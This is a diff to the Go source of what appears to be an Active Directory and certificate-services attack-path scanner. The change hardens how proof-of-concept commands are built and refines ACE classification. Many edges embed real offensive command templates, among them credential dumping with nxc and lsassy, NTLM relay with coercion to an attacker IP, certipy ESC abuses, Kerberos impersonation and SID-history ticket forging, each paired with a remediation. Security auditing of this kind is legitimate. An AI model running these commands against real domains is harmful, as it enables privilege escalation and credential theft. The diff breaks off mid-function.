@@ -15,7 +15,8 @@ import (
 
 // Build constructs an in-memory AD + ADCS attack graph from ScanData and resolves Tier-0 paths.
 func Build(data *model.ScanData) *Graph {
-	g := &Graph{}
+	g := &Graph{
+		SafePoC: true}
 	if data == nil {
 		return g
 	}
@@ -76,7 +77,7 @@ func Build(data *model.ScanData) *Graph {
 		}
 	}
 
-	addEdge := func(src, tgt, kind string, isACL, inherited bool, proof, poc, rem string) {
+	addEdge := func(src, tgt, kind string, isACL, inherited bool, proof string, poc shellCmd, rem string) {
 		if src == "" || tgt == "" || src == tgt {
 			return
 		}
@@ -85,9 +86,6 @@ func Build(data *model.ScanData) *Graph {
 			return
 		}
 		edgeSeen[key] = true
-		if poc != "" {
-			poc = safePoC(poc, nodeMap[src], nodeMap[tgt])
-		}
 		g.Edges = append(g.Edges, Edge{
 			ID:          fmt.Sprintf("e-%d", len(g.Edges)+1),
 			Source:      src,
@@ -96,7 +94,7 @@ func Build(data *model.ScanData) *Graph {
 			IsACL:       isACL,
 			Inherited:   inherited,
 			Proof:       proof,
-			PoC:         poc,
+			PoC:         string(poc),
 			Remediation: rem,
 		})
 	}
@@ -480,7 +478,7 @@ func Build(data *model.ScanData) *Graph {
 	}
 
 	// MemberOf edges (Account.MemberOf + primaryGroupID + Computer.MemberOf + Group.Members)
-	memberEdgeMeta := func(tgtID, defaultProof string) (proof, poc, rem string) {
+	memberEdgeMeta := func(tgtID, defaultProof string) (proof string, poc shellCmd, rem string) {
 		switch tgtID {
 		case "S-1-5-32-551":
 			return "Backup Operators grants SeBackupPrivilege (SAM/SYSTEM/ntds.dit extraction on DCs)",
@@ -577,7 +575,7 @@ func Build(data *model.ScanData) *Graph {
 			if tgt := resolveSPNTarget(spn); tgt != "" {
 				addEdge(src, tgt, "AllowedToDelegate", false, false,
 					fmt.Sprintf("msDS-AllowedToDelegateTo=%s [%s]", spn, t2a4d),
-					fmt.Sprintf("getST.py -spn '%s' -impersonate Administrator '%s/%s'", spn, domainFQDN, a.SAMAccountName),
+					cmdf("getST.py -spn '%s' -impersonate Administrator '%s/%s'", spn, domainFQDN, a.SAMAccountName),
 					"Remove unconstrained/protocol-transition delegation or mark targets sensitive")
 			}
 		}
@@ -585,7 +583,7 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(allowedSID, "", "")
 			addEdge(srcID, src, "AllowedToAct", true, false,
 				"msDS-AllowedToActOnBehalfOfOtherIdentity RBCD ACE",
-				fmt.Sprintf("getST.py -spn 'cifs/%s' -impersonate Administrator ...", a.SAMAccountName),
+				cmdf("getST.py -spn 'cifs/%s' -impersonate Administrator ...", a.SAMAccountName),
 				"Clear msDS-AllowedToActOnBehalfOfOtherIdentity on target object")
 		}
 	}
@@ -602,7 +600,7 @@ func Build(data *model.ScanData) *Graph {
 			if tgt := resolveSPNTarget(spn); tgt != "" {
 				addEdge(src, tgt, "AllowedToDelegate", false, false,
 					fmt.Sprintf("msDS-AllowedToDelegateTo=%s [%s]", spn, t2a4d),
-					fmt.Sprintf("getST.py -spn '%s' -impersonate Administrator '%s/%s$'", spn, domainFQDN, c.Name),
+					cmdf("getST.py -spn '%s' -impersonate Administrator '%s/%s$'", spn, domainFQDN, c.Name),
 					"Restrict constrained delegation targets or enable Protected Users")
 			}
 		}
@@ -610,7 +608,7 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(allowedSID, "", "")
 			addEdge(srcID, src, "AllowedToAct", true, false,
 				"msDS-AllowedToActOnBehalfOfOtherIdentity RBCD ACE",
-				fmt.Sprintf("getST.py -spn 'cifs/%s.%s' -impersonate Administrator ...", c.Name, domainFQDN),
+				cmdf("getST.py -spn 'cifs/%s.%s' -impersonate Administrator ...", c.Name, domainFQDN),
 				"Clear msDS-AllowedToActOnBehalfOfOtherIdentity on computer object")
 		}
 	}
@@ -635,7 +633,7 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(allowedSID, "", "")
 			addEdge(srcID, dst, "AllowedToAct", true, false,
 				"msDS-AllowedToActOnBehalfOfOtherIdentity RBCD ACE on a domain controller",
-				fmt.Sprintf("getST.py -spn 'cifs/%s' -impersonate Administrator ...", dc.Hostname),
+				cmdf("getST.py -spn 'cifs/%s' -impersonate Administrator ...", dc.Hostname),
 				"Clear msDS-AllowedToActOnBehalfOfOtherIdentity on the domain controller account")
 		}
 	}
@@ -671,7 +669,7 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(sid, "", "")
 			addEdge(srcID, tgt, "ReadGMSAPassword", true, false,
 				"msDS-GroupMSAMembership allows password retrieval",
-				fmt.Sprintf("bloodyAD get object '%s' --attr msDS-ManagedPassword", gmsa.SAMAccountName),
+				cmdf("bloodyAD get object '%s' --attr msDS-ManagedPassword", gmsa.SAMAccountName),
 				"Tighten PrincipalsAllowedToRetrieveManagedPassword on gMSA")
 		}
 	}
@@ -766,14 +764,14 @@ func Build(data *model.ScanData) *Graph {
 		if access.Implicit {
 			addEdge(srcID, targetID, "Owns", true, false,
 				"Owner of "+targetName+": implicit READ_CONTROL and WRITE_DAC (can grant itself full control)",
-				fmt.Sprintf("bloodyAD -u '%s' -p <pass> add genericAll '%s' '%s'", srcName, targetName, srcName),
+				cmdf("bloodyAD -u '%s' -p <pass> add genericAll '%s' '%s'", srcName, targetName, srcName),
 				"Set the owner of "+targetName+" to Domain Admins; for computers, consider enforcing BlockOwnerImplicitRights")
 			return
 		}
 		if kinds := limitedKinds(targetKind, targetName, srcName, access.Limited); len(kinds) > 0 {
 			addEdge(srcID, targetID, "OwnsLimitedRights", true, false,
 				"Owner of "+targetName+" but "+access.Reason+"; the owner still gets: "+strings.Join(kinds, ", "),
-				fmt.Sprintf("Abuse the OWNER RIGHTS grant on '%s' (%s)", targetName, strings.Join(kinds, ", ")),
+				cmdf("Abuse the OWNER RIGHTS grant on '%s' (%s)", targetName, shellCmd(strings.Join(kinds, ", "))),
 				"Remove or narrow the OWNER RIGHTS ACE on "+targetName+" and set a Tier-0 owner")
 		}
 	}
@@ -849,7 +847,7 @@ func Build(data *model.ScanData) *Graph {
 		return samToAccountID[strings.ToLower(s)]
 	}
 	emitHostAccess := func(hostID, hostName string, admins, rdp, psr, dcom, sessions []string) {
-		addHostPriv := func(sids []string, kind, proof, poc, rem string) {
+		addHostPriv := func(sids []string, kind, proof string, poc shellCmd, rem string) {
 			for _, sid := range sids {
 				if sid == "" || sid == hostID || isPriv(sid) {
 					continue
@@ -860,26 +858,26 @@ func Build(data *model.ScanData) *Graph {
 		}
 		addHostPriv(admins, "AdminTo",
 			"Member of local Administrators on "+hostName,
-			fmt.Sprintf("nxc smb %s -u '<user>' -p '<pass>' --sam --lsa", hostName),
+			cmdf("nxc smb %s -u '<user>' -p '<pass>' --sam --lsa", hostName),
 			"Remove non-Tier0 groups/users from local Administrators on "+hostName)
 		addHostPriv(rdp, "CanRDP",
 			"Member of Remote Desktop Users on "+hostName,
-			fmt.Sprintf("xfreerdp3 /v:%s /u:'<user>' /p:'<pass>' /cert:ignore", hostName),
+			cmdf("xfreerdp3 /v:%s /u:'<user>' /p:'<pass>' /cert:ignore", hostName),
 			"Restrict Remote Desktop Users membership on "+hostName)
 		addHostPriv(psr, "CanPSRemote",
 			"Member of Remote Management Users (WinRM) on "+hostName,
-			fmt.Sprintf("evil-winrm -i %s -u '<user>' -p '<pass>'", hostName),
+			cmdf("evil-winrm -i %s -u '<user>' -p '<pass>'", hostName),
 			"Restrict Remote Management Users membership on "+hostName)
 		addHostPriv(dcom, "ExecuteDCOM",
 			"Member of Distributed COM Users on "+hostName,
-			fmt.Sprintf("impacket-dcomexec '<domain>/<user>:<pass>@%s'", hostName),
+			cmdf("impacket-dcomexec '<domain>/<user>:<pass>@%s'", hostName),
 			"Restrict Distributed COM Users membership on "+hostName)
 		for _, rawUser := range sessions {
 			if tgtUser := resolveSessionUser(rawUser); tgtUser != "" && tgtUser != hostID {
 				userName := nodeMap[tgtUser].Name
 				addEdge(hostID, tgtUser, "HasSession", false, false,
 					"Active logon session for "+userName+" on "+hostName,
-					fmt.Sprintf("nxc smb %s -u '<admin>' -p '<pass>' -M lsassy", hostName),
+					cmdf("nxc smb %s -u '<admin>' -p '<pass>' -M lsassy", hostName),
 					"Avoid logging Tier-0 admins onto workstations; use Protected Users and Credential Guard")
 			}
 		}
@@ -944,7 +942,13 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(ace.PrincipalSID, ace.PrincipalName, ace.PrincipalType)
 			srcName := nodeMap[srcID].Name
 			scope := strings.TrimSpace(ace.InheritedObjectType)
-			if scope == "" {
+			// An inherit-only ACE on the domain root grants nothing on the domain object itself, so it
+			// becomes control of the top-level objects instead (OUs carry it further down through
+			// Contains), never an edge to the Tier-0 domain node.
+			topOnly := false
+			if scope == "" && boxKind == "domain" && ace.InheritOnly && goGenericControlKind(ace) != "" {
+				topOnly = true
+			} else if scope == "" {
 				if kind := goGenericControlKind(ace); kind != "" {
 					_, poc, rem := classifyACE(boxKind, boxName, srcName, ace)
 					addEdge(srcID, boxID, kind, true, true,
@@ -973,6 +977,9 @@ func Build(data *model.ScanData) *Graph {
 			}
 			for _, child := range descendants {
 				if !goClassMatches(scope, child.Kind) {
+					continue
+				}
+				if topOnly && underOU(child.DN, boxDN) {
 					continue
 				}
 				childKind := strings.ToLower(child.Kind)
@@ -1035,7 +1042,7 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(ace.PrincipalSID, ace.PrincipalName, ace.PrincipalType)
 			addEdge(srcID, tgtID, "ReadBitLockerRecovery", true, ace.IsInherited,
 				"Readable msFVE-RecoveryInformation password for "+tgtName,
-				fmt.Sprintf("bloodyAD -u '%s' -p <pass> get search --base '%s' --filter '(objectClass=msFVE-RecoveryInformation)' --attr msFVE-RecoveryPassword", nodeMap[srcID].Name, compDN),
+				cmdf("bloodyAD -u '%s' -p <pass> get search --base '%s' --filter '(objectClass=msFVE-RecoveryInformation)' --attr msFVE-RecoveryPassword", nodeMap[srcID].Name, dnArg(compDN)),
 				"Restrict ReadProperty on msFVE-RecoveryInformation objects to Tier-0 administrators only")
 		}
 	}
@@ -1097,13 +1104,13 @@ func Build(data *model.ScanData) *Graph {
 				if outbound {
 					addEdge(partnerID, domTargetID, "SameForestTrust", false, false,
 						"Intra-forest trust (trustAttributes="+attrs+"): "+domainFQDN+" trusts "+strings.ToUpper(partnerFQDN)+"; the forest is the security boundary, so ExtraSids (Enterprise Admins RID 519) crosses it",
-						fmt.Sprintf("raiseChild.py '%s/Administrator:<pass>'", strings.ToLower(partnerFQDN)),
+						cmdf("raiseChild.py '%s/Administrator:<pass>'", strings.ToLower(partnerFQDN)),
 						"Treat every domain in the forest as Tier-0: a compromise of any DC compromises the forest")
 				}
 				if inbound {
 					addEdge(domTargetID, partnerID, "SameForestTrust", false, false,
 						"Intra-forest trust (trustAttributes="+attrs+"): "+strings.ToUpper(partnerFQDN)+" trusts "+domainFQDN+"; ExtraSids crosses domains inside a forest",
-						fmt.Sprintf("raiseChild.py '%s/Administrator:<pass>'", strings.ToLower(domainFQDN)),
+						cmdf("raiseChild.py '%s/Administrator:<pass>'", strings.ToLower(domainFQDN)),
 						"Treat every domain in the forest as Tier-0: a compromise of any DC compromises the forest")
 				}
 				continue
@@ -1128,13 +1135,13 @@ func Build(data *model.ScanData) *Graph {
 			if inbound && tr.TrustAttributes&0x800 != 0 {
 				addEdge(partnerID, domTargetID, "AbuseTGTDelegation", false, false,
 					strings.ToUpper(partnerFQDN)+" trusts "+domainFQDN+" and the trust has CROSS_ORGANIZATION_ENABLE_TGT_DELEGATION (0x800, trustAttributes="+attrs+"): a DC of "+domainFQDN+" coerced to an unconstrained-delegation host in "+strings.ToUpper(partnerFQDN)+" leaves its TGT there",
-					fmt.Sprintf("Rubeus monitor on an unconstrained host in %s; coercer coerce -t <%s DC> -l <that host>; Rubeus ptt; secretsdump.py -k <%s DC>", strings.ToLower(partnerFQDN), strings.ToLower(domainFQDN), strings.ToLower(domainFQDN)),
-					"Disable TGT delegation across the trust: netdom trust "+strings.ToLower(domainFQDN)+" /domain:"+strings.ToLower(partnerFQDN)+" /EnableTGTDelegation:No")
+					cmdf("Rubeus monitor on an unconstrained host in %s; coercer coerce -t <%s DC> -l <that host>; Rubeus ptt; secretsdump.py -k <%s DC>", strings.ToLower(partnerFQDN), strings.ToLower(domainFQDN), strings.ToLower(domainFQDN)),
+					"Disable TGT delegation across the trust: netdom trust "+shellSafe(strings.ToLower(domainFQDN))+" /domain:"+shellSafe(strings.ToLower(partnerFQDN))+" /EnableTGTDelegation:No")
 			}
 			if noFilter && outbound {
 				addEdge(partnerID, domTargetID, "SpoofSIDHistory", false, false,
 					domainFQDN+" trusts "+strings.ToUpper(partnerFQDN)+" (trustAttributes="+attrs+"); "+why,
-					fmt.Sprintf("ticketer.py -domain %s -aesKey <krbtgt_aes> -extra-sid %s-<rid_ge_1000> <user>", strings.ToLower(partnerFQDN), domTargetID),
+					cmdf("ticketer.py -domain %s -aesKey <krbtgt_aes> -extra-sid %s-<rid_ge_1000> <user>", strings.ToLower(partnerFQDN), domTargetID),
 					"Enable SID filtering (netdom trust /quarantine:yes for external trusts) and clear TREAT_AS_EXTERNAL / SID history on forest trusts (netdom trust /enablesidhistory:no)")
 			}
 		}
@@ -1267,7 +1274,7 @@ func Build(data *model.ScanData) *Graph {
 			srcID := ensurePrincipalNode(ace.PrincipalSID, ace.PrincipalName, ace.PrincipalType)
 			addEdge(srcID, caID, "ESC7", true, false,
 				right+" right in the security descriptor of CA "+ca.Name,
-				fmt.Sprintf("certipy ca -u '%s' -p <pass> -ca '%s' -add-officer '%s' && certipy ca -ca '%s' -issue-request <id>", nodeMap[srcID].Name, ca.Name, nodeMap[srcID].Name, ca.Name),
+				cmdf("certipy ca -u '%s' -p <pass> -ca '%s' -add-officer '%s' && certipy ca -ca '%s' -issue-request <id>", nodeMap[srcID].Name, ca.Name, nodeMap[srcID].Name, ca.Name),
 				"Remove ManageCA/ManageCertificates rights for non-Tier0 principals on CA "+ca.Name)
 		}
 
@@ -1281,7 +1288,7 @@ func Build(data *model.ScanData) *Graph {
 				srcID := ensurePrincipalNode(sid, "", "")
 				addEdge(srcID, caID, "ESC6", true, false,
 					"CA sets EDITF_ATTRIBUTESUBJECTALTNAME2 (any request may carry a SAN) and this principal can enroll in a client-authentication template it publishes",
-					fmt.Sprintf("certipy req -u user@%s -p pass -ca '%s' -template User -upn Administrator@%s", domainFQDN, ca.Name, domainFQDN),
+					cmdf("certipy req -u user@%s -p pass -ca '%s' -template User -upn Administrator@%s", domainFQDN, ca.Name, domainFQDN),
 					"Disable EDITF_ATTRIBUTESUBJECTALTNAME2 on CA policy EditFlags")
 			}
 		}
@@ -1289,14 +1296,14 @@ func Build(data *model.ScanData) *Graph {
 			lowPriv := firstLowPrivGroup(domainSID)
 			addEdge(lowPriv, caID, "ESC8", false, false,
 				"HTTP/HTTPS /certsrv/ allows NTLM without EPA",
-				fmt.Sprintf("impacket-ntlmrelayx -t http://%s/certsrv/certfnsh.asp -smb2support --adcs", ca.DNSName),
+				cmdf("impacket-ntlmrelayx -t http://%s/certsrv/certfnsh.asp -smb2support --adcs", ca.DNSName),
 				"Disable Web Enrollment or enforce HTTPS + EPA")
 		}
 		if ca.RPCInterfaceUnencrypted != nil && *ca.RPCInterfaceUnencrypted && relayable && domTargetID != "" {
 			lowPriv := firstLowPrivGroup(domainSID)
 			addEdge(lowPriv, caID, "ESC11", false, false,
 				"CA ICPR RPC interface allows unencrypted requests (IF_ENFORCEENCRYPTICERTREQUEST disabled)",
-				fmt.Sprintf("certipy relay -target 'rpc://%s' -ca '%s' -template DomainController", ca.DNSName, ca.Name),
+				cmdf("certipy relay -target 'rpc://%s' -ca '%s' -template DomainController", ca.DNSName, ca.Name),
 				"Enable IF_ENFORCEENCRYPTICERTREQUEST on CA InterfaceFlags and restart certsvc")
 		}
 	}
@@ -1334,17 +1341,17 @@ func Build(data *model.ScanData) *Graph {
 		}
 
 		targetCAIDs := caIDs
-		caNameArg := "<CA>"
+		caNameArg := shellCmd("<CA>")
 		if len(tmpl.PublishedOnCAs) > 0 {
 			targetCAIDs = make([]string, 0, len(tmpl.PublishedOnCAs))
 			for _, cn := range tmpl.PublishedOnCAs {
 				targetCAIDs = append(targetCAIDs, "CA:"+strings.ToUpper(cn))
 			}
-			caNameArg = "'" + tmpl.PublishedOnCAs[0] + "'"
+			caNameArg = cmdf("'%s'", tmpl.PublishedOnCAs[0])
 		}
-		keySizeFlag := ""
+		keySizeFlag := shellCmd("")
 		if tmpl.MinKeySize > 2048 {
-			keySizeFlag = fmt.Sprintf(" -key-size %d", tmpl.MinKeySize)
+			keySizeFlag = cmdf(" -key-size %d", tmpl.MinKeySize)
 		}
 
 		// ESC4: a non-privileged principal can rewrite this published template into ESC1. It
@@ -1355,7 +1362,7 @@ func Build(data *model.ScanData) *Graph {
 				for _, caID := range caIDsFor(cas, targetCAIDs) {
 					addEdge(tmplID, caID, "ESC4", false, false,
 						fmt.Sprintf("ESC4: modifiable template %s published on an NTAuth CA can be reconfigured into ESC1", tmpl.Name),
-						fmt.Sprintf("certipy template -u user@%s -p pass -template '%s' -save-old && certipy req -u user@%s -p pass -ca %s -template '%s'%s -upn Administrator@%s", domainFQDN, tmpl.Name, domainFQDN, caNameArg, tmpl.Name, keySizeFlag, domainFQDN),
+						cmdf("certipy template -u user@%s -p pass -template '%s' -save-old && certipy req -u user@%s -p pass -ca %s -template '%s'%s -upn Administrator@%s", domainFQDN, tmpl.Name, domainFQDN, caNameArg, tmpl.Name, keySizeFlag, domainFQDN),
 						"Restrict WriteDacl/WriteOwner/WriteProperty/GenericAll on template "+tmpl.Name+" to Tier-0")
 				}
 			}
@@ -1388,7 +1395,7 @@ func Build(data *model.ScanData) *Graph {
 					for _, caID := range escCAIDs {
 						addEdge(tmplID, caID, escKind, false, false,
 							fmt.Sprintf("%s: template %s can mint privileged auth cert", escKind, tmpl.Name),
-							fmt.Sprintf("certipy req -u user@%s -p pass -ca %s -template '%s'%s -upn Administrator@%s", domainFQDN, caNameArg, tmpl.Name, keySizeFlag, domainFQDN),
+							cmdf("certipy req -u user@%s -p pass -ca %s -template '%s'%s -upn Administrator@%s", domainFQDN, caNameArg, tmpl.Name, keySizeFlag, domainFQDN),
 							"Disable EnrolleeSuppliesSubject, enable Manager Approval, or restrict Enroll ACL")
 					}
 				}
@@ -1422,7 +1429,7 @@ func Build(data *model.ScanData) *Graph {
 					}
 					addEdge(tmplID, grpID, "ESC13", false, false,
 						fmt.Sprintf("ESC13: %s issuance policy maps to group %s", tmpl.Name, shortDNName(grpDN)),
-						fmt.Sprintf("certipy req -u user@%s -p pass -ca %s -template '%s'%s && certipy auth -pfx user.pfx -domain %s", domainFQDN, caNameArg, tmpl.Name, keySizeFlag, domainFQDN),
+						cmdf("certipy req -u user@%s -p pass -ca %s -template '%s'%s && certipy auth -pfx user.pfx -domain %s", domainFQDN, caNameArg, tmpl.Name, keySizeFlag, domainFQDN),
 						"Remove msDS-OIDToGroupLink or restrict template enrollment permissions")
 				}
 			}
@@ -1509,36 +1516,53 @@ var aceKindTargets = map[string][]string{
 }
 
 // classifyACE names the attack edge an ACE gives on a target, or returns "" when it gives none.
-func classifyACE(targetKind, targetName, srcName string, ace model.ACE) (kind, poc, rem string) {
-	kind, poc, rem = classifyACERights(targetKind, targetName, srcName, ace)
-	if targets, limited := aceKindTargets[kind]; limited && !slices.Contains(targets, targetKind) {
-		return "", "", ""
+func classifyACE(targetKind, targetName, srcName string, ace model.ACE) (kind string, poc shellCmd, rem string) {
+	// One ACE can hold several rights. When the first right found does nothing on this kind of
+	// object (all extended rights on a group), the rest of the mask may still matter (Self on a
+	// group is AddSelf), so drop that right's bit and look again.
+	for range 3 {
+		kind, poc, rem = classifyACERights(targetKind, targetName, srcName, ace)
+		targets, limited := aceKindTargets[kind]
+		if !limited || slices.Contains(targets, targetKind) {
+			return kind, poc, rem
+		}
+		var bit uint32
+		switch kind {
+		case "ForceChangePassword", "AllExtendedRights", "ReadLAPSPassword", "GetChanges", "GetChangesAll":
+			bit = 0x100
+		default: // property writes
+			bit = 0x20
+		}
+		if ace.AccessMask&bit == 0 {
+			break
+		}
+		ace.AccessMask &^= bit
 	}
-	return kind, poc, rem
+	return "", "", ""
 }
 
-func classifyACERights(targetKind, targetName, srcName string, ace model.ACE) (kind, poc, rem string) {
+func classifyACERights(targetKind, targetName, srcName string, ace model.ACE) (kind string, poc shellCmd, rem string) {
 	otLower := strings.ToLower(ace.ObjectType)
 	// 0xF01FF is the AD "full control" mask: how GenericAll appears once the generic bit is mapped.
 	if ace.AccessMask&0x10000000 != 0 || ace.AccessMask&0xF01FF == 0xF01FF {
 		return "GenericAll",
-			fmt.Sprintf("bloodyAD -u '%s' -p <pass> add genericAll '%s' ...", srcName, targetName),
+			cmdf("bloodyAD -u '%s' -p <pass> add genericAll '%s' ...", srcName, targetName),
 			"Remove non-Tier0 GenericAll ACE from " + targetName
 	}
 	if ace.AccessMask&0x40000 != 0 {
 		return "WriteDacl",
-			fmt.Sprintf("bloodyAD add genericAll / DACL write on '%s'", targetName),
+			cmdf("bloodyAD add genericAll / DACL write on '%s'", targetName),
 			"Remove non-Tier0 WriteDacl ACE from " + targetName
 	}
 	if ace.AccessMask&0x80000 != 0 {
 		return "WriteOwner",
-			fmt.Sprintf("bloodyAD set owner '%s' '%s'", targetName, srcName),
+			cmdf("bloodyAD set owner '%s' '%s'", targetName, srcName),
 			"Restore Tier-0 owner and remove WriteOwner ACE on " + targetName
 	}
 	if ace.AccessMask&0x40000000 != 0 || (ace.AccessMask&0x20 != 0 && ace.ObjectType == "" && targetKind != "template" && targetKind != "ca") {
-		pocStr := fmt.Sprintf("Targeted Kerberoast / Shadow Credentials / RBCD on '%s'", targetName)
+		pocStr := cmdf("Targeted Kerberoast / Shadow Credentials / RBCD on '%s'", targetName)
 		if targetKind == "computer" {
-			pocStr = fmt.Sprintf("certipy shadow auto -u '%s' -p <pass> -account '%s' (or RBCD via msDS-AllowedToActOnBehalfOfOtherIdentity)", srcName, targetName)
+			pocStr = cmdf("certipy shadow auto -u '%s' -p <pass> -account '%s' (or RBCD via msDS-AllowedToActOnBehalfOfOtherIdentity)", srcName, targetName)
 		}
 		return "GenericWrite",
 			pocStr,
@@ -1559,12 +1583,12 @@ func classifyACERights(targetKind, targetName, srcName string, ace model.ACE) (k
 		}
 		if strings.Contains(otLower, "00299570") {
 			return "ForceChangePassword",
-				fmt.Sprintf("bloodyAD set password '%s' 'NewPass123!'", targetName),
+				cmdf("bloodyAD set password '%s' 'NewPass123!'", targetName),
 				"Remove User-Force-Change-Password ACE"
 		}
 		if strings.Contains(otLower, "ms-mcs-admpwd") || strings.Contains(otLower, "mslaps-password") || strings.Contains(otLower, "mslaps-encryptedpassword") {
 			return "ReadLAPSPassword",
-				fmt.Sprintf("nxc ldap <dc> -u '%s' -p <pass> -M laps", srcName),
+				cmdf("nxc ldap <dc> -u '%s' -p <pass> -M laps", srcName),
 				"Restrict LAPS password read rights on " + targetName + " to Tier-1/Tier-0 admins"
 		}
 		if (strings.Contains(otLower, "0e10c968") || strings.Contains(otLower, "a05b8cc2")) && targetKind != "ca" {
@@ -1572,7 +1596,7 @@ func classifyACERights(targetKind, targetName, srcName string, ace model.ACE) (k
 		}
 		if ace.ObjectType == "" && targetKind != "ca" && targetKind != "template" {
 			return "AllExtendedRights",
-				fmt.Sprintf("AllExtendedRights on '%s' (ForceChangePassword / ReadLAPSPassword / DCSync on domain)", targetName),
+				cmdf("AllExtendedRights on '%s' (ForceChangePassword / ReadLAPSPassword / DCSync on domain)", targetName),
 				"Remove unfiltered AllExtendedRights ACE from " + targetName
 		}
 	}
@@ -1580,38 +1604,38 @@ func classifyACERights(targetKind, targetName, srcName string, ace model.ACE) (k
 		switch {
 		case strings.Contains(otLower, "bf9679c0"):
 			return "AddMember",
-				fmt.Sprintf("bloodyAD add groupMember '%s' '%s'", targetName, srcName),
+				cmdf("bloodyAD add groupMember '%s' '%s'", targetName, srcName),
 				"Remove WriteProperty(member) ACE from " + targetName
 		case strings.Contains(otLower, "5b47d60f"):
 			return "AddKeyCredentialLink",
-				fmt.Sprintf("certipy shadow auto -u '%s' -p <pass> -account '%s'", srcName, targetName),
+				cmdf("certipy shadow auto -u '%s' -p <pass> -account '%s'", srcName, targetName),
 				"Remove WriteProperty(msDS-KeyCredentialLink) ACE"
 		case strings.Contains(otLower, "00fbf30c"):
 			return "WriteAltSecurityIdentities",
-				fmt.Sprintf("bloodyAD set object '%s' altSecurityIdentities -v 'X509:<I>...<SR>...' && gettgtpkinit.py -cert-pfx cert.pfx '%s'", targetName, targetName),
+				cmdf("bloodyAD set object '%s' altSecurityIdentities -v 'X509:<I>...<SR>...' && gettgtpkinit.py -cert-pfx cert.pfx '%s'", targetName, targetName),
 				"Remove WriteProperty(altSecurityIdentities) ACE from " + targetName
 		case strings.Contains(otLower, "3f78c3e5"):
 			return "WriteAccountRestrictions",
-				fmt.Sprintf("bloodyAD set object '%s' msDS-AllowedToActOnBehalfOfOtherIdentity ... && getST.py -spn 'cifs/%s' -impersonate Administrator", targetName, targetName),
+				cmdf("bloodyAD set object '%s' msDS-AllowedToActOnBehalfOfOtherIdentity ... && getST.py -spn 'cifs/%s' -impersonate Administrator", targetName, targetName),
 				"Remove WriteProperty(msDS-AllowedToActOnBehalfOfOtherIdentity) ACE from " + targetName
 		case strings.Contains(otLower, "f3a64788"):
 			return "WriteSPN",
-				fmt.Sprintf("bloodyAD set object '%s' servicePrincipalName -v 'http/fake'", targetName),
+				cmdf("bloodyAD set object '%s' servicePrincipalName -v 'http/fake'", targetName),
 				"Remove WriteProperty(servicePrincipalName) ACE"
 		case targetKind == "template" && !strings.Contains(otLower, "0e10c968") && !strings.Contains(otLower, "a05b8cc2"):
 			return "WriteProperty",
-				fmt.Sprintf("certipy template -u '%s' -p <pass> -template '%s' -save-old", srcName, targetName),
+				cmdf("certipy template -u '%s' -p <pass> -template '%s' -save-old", srcName, targetName),
 				"Remove WriteProperty ACE on certificate template " + targetName
 		}
 	}
 	if targetKind == "group" && ace.AccessMask&0x8 != 0 && (ace.ObjectType == "" || strings.Contains(otLower, "bf9679c0")) {
 		return "AddSelf",
-			fmt.Sprintf("bloodyAD add groupMember '%s' '%s'", targetName, srcName),
+			cmdf("bloodyAD add groupMember '%s' '%s'", targetName, srcName),
 			"Remove Self-Membership (ADS_RIGHT_DS_SELF) ACE from " + targetName
 	}
 	if targetKind == "ou" && ace.AccessMask&0x1 != 0 && (ace.ObjectType == "" || strings.Contains(otLower, "bf967a86") || strings.Contains(otLower, "bf967aba")) {
 		return "CreateChild",
-			fmt.Sprintf("bloodyAD add computer 'PWNPC' '<pass>' --ou '%s'", targetName),
+			cmdf("bloodyAD add computer 'PWNPC' '<pass>' --ou '%s'", targetName),
 			"Remove non-Tier0 CreateChild ACE from OU " + targetName
 	}
 	return "", "", ""
@@ -1881,18 +1905,18 @@ func parentDNOf(dn string) string {
 }
 
 // relayEdgeText gives the abuse command and the fix for a coerce-and-relay edge.
-func relayEdgeText(p relay.Path) (poc, rem string) {
-	coerced := "<coerced host>"
+func relayEdgeText(p relay.Path) (poc shellCmd, rem string) {
+	coerced := any(shellCmd("<coerced host>"))
 	if len(p.Coerced) > 0 {
 		coerced = strings.ToLower(p.Coerced[0])
 	}
-	to := "<relay target>"
+	to := any(shellCmd("<relay target>"))
 	if len(p.RelayTo) > 0 {
 		to = strings.ToLower(p.RelayTo[0])
 	}
 	switch p.Kind {
 	case relay.KindSMB:
-		return fmt.Sprintf("impacket-ntlmrelayx -t smb://%s -smb2support -socks ; coercer coerce -t %s -l <attacker_ip> -u '<user>' -p '<pass>'", strings.ToLower(p.TargetName), coerced),
+		return cmdf("impacket-ntlmrelayx -t smb://%s -smb2support -socks ; coercer coerce -t %s -l <attacker_ip> -u '<user>' -p '<pass>'", strings.ToLower(p.TargetName), coerced),
 			"Require SMB signing on " + p.TargetName + " and remove computer accounts from its local Administrators"
 	case relay.KindLDAP, relay.KindLDAPS:
 		scheme := "ldap"
@@ -1901,18 +1925,34 @@ func relayEdgeText(p relay.Path) (poc, rem string) {
 			scheme = "ldaps"
 			fix = "Require LDAPS channel binding (LdapEnforceChannelBinding=2) on every DC"
 		}
-		return fmt.Sprintf("impacket-ntlmrelayx -t %s://%s --delegate-access ; PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' %s", scheme, to, coerced),
+		return cmdf("impacket-ntlmrelayx -t %s://%s --delegate-access ; PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' %s", scheme, to, coerced),
 			fix + ", and stop the WebClient service on " + p.TargetName + " if it is not needed"
 	case relay.KindADCS:
 		tmpl := "Machine"
 		if p.TargetIsDC {
 			tmpl = "DomainController"
 		}
-		return fmt.Sprintf("impacket-ntlmrelayx -t http://%s/certsrv/certfnsh.asp -smb2support --adcs --template %s ; PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> %s", to, tmpl, coerced),
+		return cmdf("impacket-ntlmrelayx -t http://%s/certsrv/certfnsh.asp -smb2support --adcs --template %s ; PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> %s", to, tmpl, coerced),
 			"Disable NTLM on the CA web enrollment endpoints or require HTTPS with Extended Protection (EPA)"
 	case relay.KindADCSRPC:
-		return fmt.Sprintf("certipy relay -target rpc://%s -ca '%s' ; PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> %s", to, p.RelayTo[0], coerced),
